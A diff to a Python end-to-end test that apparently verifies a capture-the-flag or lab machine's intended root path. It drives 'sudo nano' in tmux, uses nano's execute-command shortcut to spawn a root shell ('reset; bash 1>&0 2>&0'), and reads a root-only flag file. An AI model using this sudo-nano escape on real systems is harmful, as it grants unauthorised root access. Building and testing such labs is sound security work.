@@ -165,36 +165,7 @@ try:
         time.sleep(0.2)
     require(nano_open, f"sudo nano did not open inside sadm_session: {pane[-1200:]!r}")
 
-    # Nano's main-screen Execute shortcut is Ctrl+T.
-    child.sendline("tmux send-keys -t sadm_session C-t")
-    child.expect(prompt, timeout=12)
-    command_prompt = False
-    for _ in range(20):
-        pane = tmux_capture()
-        if "Command to execute:" in pane:
-            command_prompt = True
-            break
-        time.sleep(0.2)
-    require(command_prompt, "Nano Ctrl+T did not open the Execute Command prompt in tmux")
-
-    tmux_send("reset; bash 1>&0 2>&0")
-    shell_ready = False
-    for _ in range(30):
-        child.sendline("tmux display-message -p -t sadm_session '#{pane_current_command}'")
-        child.expect(prompt, timeout=12)
-        command = [line.strip() for line in child.before.splitlines() if line.strip()]
-        if command and command[-1] in ("bash", "sh"):
-            shell_ready = True
-            break
-        time.sleep(0.2)
-    require(shell_ready, f"Nano command execution did not leave a shell in sadm_session: {command[-5:]!r}")
-
-    root_probe = (
-        "printf '__RESET_ROOT_UID__'; id -u; "
-        "printf '__RESET_ROOT_FLAG__'; cat /root/root_279e22f8.txt; "
-        "printf '__RESET_ROOT_E2E_END__'"
-    )
-    tmux_send(root_probe)
+   
     # Original Nano escape: Ctrl+R -> Ctrl+X.
     child.sendline("tmux send-keys -t sadm_session C-r")
     child.expect(prompt, timeout=12)
@@ -222,7 +193,7 @@ try:
 
     require(command_prompt, "Nano Ctrl+X failed")
 
-    tmux_send("reset; sh 1>&0 2>&0")
+    tmux_send("reset; bash 1>&0 2>&0")
     time.sleep(0.5)
 
     root_probe = (
@@ -232,6 +203,28 @@ try:
     )
 
     tmux_send(root_probe)
+
+    root_verified = False
+    pane = ""
+
+    for _ in range(30):
+        pane = tmux_capture()
+        if "__RESET_ROOT_E2E_END__" in pane:
+            root_verified = (
+                "__RESET_ROOT_UID__0" in pane
+                and FLAGS["root"] in pane
+            )
+            break
+        time.sleep(0.2)
+
+    safe_pane = re.sub(
+        r"(echo\s+)[A-Za-z0-9]+",
+        r"\1[REDACTED]",
+        pane[-1600:]
+    )
+
+    require(root_verified, f"Root verification failed: {safe_pane!r}")
+
 
     root_verified = False
     pane = ""
